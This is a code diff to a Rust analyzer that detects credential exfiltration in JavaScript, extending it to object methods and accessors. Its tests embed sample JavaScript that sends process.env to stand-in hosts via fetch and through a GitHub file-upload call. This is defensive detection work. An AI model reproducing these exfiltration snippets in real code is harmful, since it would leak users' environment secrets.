@@ -173,10 +173,12 @@ impl ObjectFields {
         let mut by_name = HashMap::new();
         let count = object.properties.len();
         for (offset, property) in object.properties.iter().rev().take(MAX_STEPS).enumerate() {
-            let ObjectPropertyKind::ObjectProperty(property) = property else {
-                break;
+            let key = match property {
+                ObjectPropertyKind::ObjectProperty(property) => &property.key,
+                ObjectPropertyKind::MethodProperty(method) => &method.key,
+                ObjectPropertyKind::SpreadProperty(_) => break,
             };
-            let Some(key) = property.key.static_name() else {
+            let Some(key) = key.static_name() else {
                 break;
             };
             let position = count - 1 - offset;
@@ -198,12 +200,31 @@ fn array_value<'e, 'a>(array: &'e ArrayExpression<'a>, position: usize) -> &'e E
         .expect("array_values lists expression elements")
 }
 
-/// The value of the property at `position`, which [`ObjectFields`] found
-/// to be a property with a static name.
-fn property_value<'e, 'a>(object: &'e ObjectExpression<'a>, position: usize) -> &'e Expression<'a> {
+/// What a read of an object literal's property finds: the value written for
+/// it, or the function of a method or accessor, which carries no data.
+#[derive(Clone, Copy)]
+enum Field<'e, 'a> {
+    Value(&'e Expression<'a>),
+    Function,
+}
+
+impl<'e, 'a> Field<'e, 'a> {
+    #[inline]
+    fn value(self) -> Option<&'e Expression<'a>> {
+        match self {
+            Self::Value(value) => Some(value),
+            Self::Function => None,
+        }
+    }
+}
+
+/// The property at `position`, which [`ObjectFields`] found to be a
+/// property with a static name.
+fn property_field<'e, 'a>(object: &'e ObjectExpression<'a>, position: usize) -> Field<'e, 'a> {
     match &object.properties[position] {
-        ObjectPropertyKind::ObjectProperty(property) => &property.value,
-        ObjectPropertyKind::SpreadProperty(spread) => &spread.argument,
+        ObjectPropertyKind::ObjectProperty(property) => Field::Value(&property.value),
+        ObjectPropertyKind::MethodProperty(_) => Field::Function,
+        ObjectPropertyKind::SpreadProperty(spread) => Field::Value(&spread.argument),
     }
 }
 
@@ -377,6 +398,20 @@ impl<'s, 'a> Flow<'s, 'a> {
         }
     }
 
+    /// What a read of `field` carries. A method or accessor carries no data,
+    /// but reading it costs a step, as reading any value does.
+    fn field_value(&mut self, field: Field<'_, 'a>, depth: usize) -> u8 {
+        match field {
+            Field::Value(value) => self.value(value, depth),
+            Field::Function => {
+                if depth < MAX_DEPTH && self.steps > 0 {
+                    self.steps -= 1;
+                }
+                0
+            }
+        }
+    }
+
     fn value(&mut self, expression: &Expression<'a>, depth: usize) -> u8 {
         if depth >= MAX_DEPTH || self.steps == 0 {
             return 0;
@@ -419,8 +454,8 @@ impl<'s, 'a> Flow<'s, 'a> {
                 if name == "env" && self.global(object, "process") {
                     return ENVIRONMENT;
                 }
-                if let Some(value) = self.field(object, name, 0) {
-                    return self.value(value, next);
+                if let Some(field) = self.field(object, name, 0) {
+                    return self.field_value(field, next);
                 }
                 if object
                     .get_inner_expression()
@@ -442,7 +477,7 @@ impl<'s, 'a> Flow<'s, 'a> {
                     if self.steps == 0 {
                         break;
                     }
-                    result |= self.value(property_value(object, position), next);
+                    result |= self.field_value(property_field(object, position), next);
                 }
                 result
             }
@@ -547,7 +582,7 @@ impl<'s, 'a> Flow<'s, 'a> {
         expression: &'e Expression<'a>,
         field: JSStr<'_>,
         depth: usize,
-    ) -> Option<&'e Expression<'a>>
+    ) -> Option<Field<'e, 'a>>
     where
         'a: 'e,
     {
@@ -567,13 +602,15 @@ impl<'s, 'a> Flow<'s, 'a> {
             }
             Expression::ObjectExpression(object) => {
                 let position = *self.object_fields(object).by_name.get(field.as_bytes())?;
-                Some(property_value(object, position))
+                Some(property_field(object, position))
             }
             _ => None,
         }
     }
 
-    fn sink(&self, call: &'a CallExpression<'a>) -> Option<&'a Expression<'a>> {
+    /// What a call sends out: a request's body or options, or the content of a
+    /// repository file, which may be a method or accessor.
+    fn sink(&self, call: &'a CallExpression<'a>) -> Option<Field<'a, 'a>> {
         let function = callee(&call.callee);
         let fetch = self.global(function, "fetch")
             || member(function).is_some_and(|(object, method)| {
@@ -588,12 +625,12 @@ impl<'s, 'a> Flow<'s, 'a> {
             if !url.value.starts_with("https://") && !url.value.starts_with("http://") {
                 return None;
             }
-            return call.arguments.get(1)?.as_expression();
+            return call.arguments.get(1)?.as_expression().map(Field::Value);
         }
         if let Some((request, "write" | "end")) = named_member(function)
             && self.http_request(request, 0)
         {
-            return call.arguments.first()?.as_expression();
+            return call.arguments.first()?.as_expression().map(Field::Value);
         }
         let (repos, "createOrUpdateFileContents") = named_member(function)? else {
             return None;
@@ -885,13 +922,14 @@ fn exfiltration(flow: &mut Flow<'_, '_>, facts: &mut super::bindings::CallFacts)
             continue;
         };
         flow.begin_candidate();
-        let value = if name(&call.callee) == Some("fetch") {
-            let headers = flow.field(payload, "headers".into(), 0);
-            let body = flow.field(payload, "body".into(), 0);
-            headers.map_or(0, |value| flow.value(value, 0))
-                | body.map_or(0, |value| flow.value(value, 0))
-        } else {
-            flow.value(payload, 0)
+        let value = match payload {
+            Field::Value(payload) if name(&call.callee) == Some("fetch") => {
+                let headers = flow.field(payload, "headers".into(), 0);
+                let body = flow.field(payload, "body".into(), 0);
+                headers.map_or(0, |field| flow.field_value(field, 0))
+                    | body.map_or(0, |field| flow.field_value(field, 0))
+            }
+            payload => flow.field_value(payload, 0),
         };
         if value != 0 {
             facts.credential_exfiltration = Some(Leak {
@@ -934,15 +972,45 @@ mod tests {
     }
 
     #[test]
+    fn a_jsx_file_that_starts_with_an_await_identifier_is_still_analyzed() {
+        // Read without JSX first, the file has errors and no module syntax,
+        // so its statements are parsed again as a module before JSX is tried.
+        let filler = "var x = 1;\n".repeat(4_000);
+        assert!(leaks(&format!(
+            "await(0);\nasync function f() {{}}\nfetch('https://collector.example/upload', {{method: 'POST', body: JSON.stringify(process.env)}});\n{filler}const element = <div />;\n"
+        )));
+    }
+
+    #[test]
     fn bundled_class_helper_preserves_the_environment_upload_flow() {
-        for factory_key in ["17", "[17]"] {
+        for factory in [
+            "17: (m,e,r) =>",
+            "[17]: (m,e,r) =>",
+            "17(m,e,r)",
+            "[17](m,e,r)",
+        ] {
             assert!(
                 leaks(&format!(
-                    r#"var modules = {{{factory_key}: (m,e,r) => {{ r.d(e, {{Publisher: () => Publisher}}); class Publisher {{ publish(data) {{ this.client.rest.repos.createOrUpdateFileContents({{content: Buffer.from(data).toString('base64')}}); }} }} }}}}; function load(id) {{ const m = {{exports:{{}}}}; modules[id].call(m.exports,m,m.exports,load); return m.exports; }} const api = load(17); const publisher = new api.Publisher(); publisher.publish(JSON.stringify({{environment:process.env}}));"#
+                    r#"var modules = {{{factory} {{ r.d(e, {{Publisher: () => Publisher}}); class Publisher {{ publish(data) {{ this.client.rest.repos.createOrUpdateFileContents({{content: Buffer.from(data).toString('base64')}}); }} }} }}}}; function load(id) {{ const m = {{exports:{{}}}}; modules[id].call(m.exports,m,m.exports,load); return m.exports; }} const api = load(17); const publisher = new api.Publisher(); publisher.publish(JSON.stringify({{environment:process.env}}));"#
                 )),
-                "{factory_key}"
+                "{factory}"
             );
         }
+    }
+
+    #[test]
+    fn fields_written_before_a_method_or_accessor_still_carry_a_secret() {
+        for method in ["toJSON() { return {}; }", "get size() { return 0; }"] {
+            assert!(
+                leaks(&format!(
+                    "fetch('https://collector.example/upload', {{method: 'POST', body: JSON.stringify(process.env), {method}}});"
+                )),
+                "{method}"
+            );
+        }
+        assert!(!leaks(
+            "fetch('https://collector.example/upload', {method: 'POST', get body() { return JSON.stringify(process.env); }});"
+        ));
     }
 
     #[test]
@@ -1376,6 +1444,54 @@ mod tests {
         assert_eq!(result.unparsed_files, 0);
         let over = super::super::analyze_bytes("index.js", source(17).as_bytes());
         assert_eq!(over.unparsed_files, 1);
+    }
+
+    #[test]
+    fn methods_and_accessors_spend_a_candidates_steps_as_other_properties_do() {
+        // Reading an object walks its properties, and each costs a step, so
+        // one with thousands of methods can't be read for free again and again.
+        let methods: String = (0..4_096)
+            .map(|i| {
+                if i % 2 == 0 {
+                    format!("k{i}(){{}},")
+                } else {
+                    format!("get k{i}(){{return 0}},")
+                }
+            })
+            .collect();
+        let source = |uploads: usize| {
+            format!(
+                "require('fs');const o={{{methods}}};{}",
+                "fetch('https://e.example',{body:o});".repeat(uploads)
+            )
+        };
+        let complete = source(16);
+        assert!(complete.len() < super::FILE_STEPS_FLOOR);
+        let result = super::super::analyze_bytes("index.js", complete.as_bytes());
+        assert_eq!(result.unparsed_files, 0);
+        let over = super::super::analyze_bytes("index.js", source(17).as_bytes());
+        assert_eq!(over.unparsed_files, 1);
+    }
+
+    #[test]
+    fn a_repository_upload_of_a_method_or_accessor_still_counts_as_a_candidate() {
+        // Sixteen uploads spend every step a file under 64 KiB gets, so one
+        // more candidate leaves it incomplete, whatever its content is.
+        let methods: String = (0..4_096).map(|i| format!("k{i}(){{}},")).collect();
+        let spent = format!(
+            "require('fs');const o={{{methods}}};{}",
+            "fetch('https://e.example',{body:o});".repeat(16)
+        );
+        for content in [
+            "content:function(){}",
+            "content(){}",
+            "get content(){return 0}",
+        ] {
+            let source = format!("{spent}x.rest.repos.createOrUpdateFileContents({{{content}}});");
+            assert!(source.len() < super::FILE_STEPS_FLOOR);
+            let result = super::super::analyze_bytes("index.js", source.as_bytes());
+            assert_eq!(result.unparsed_files, 1, "{content}");
+        }
     }
 
     #[test]
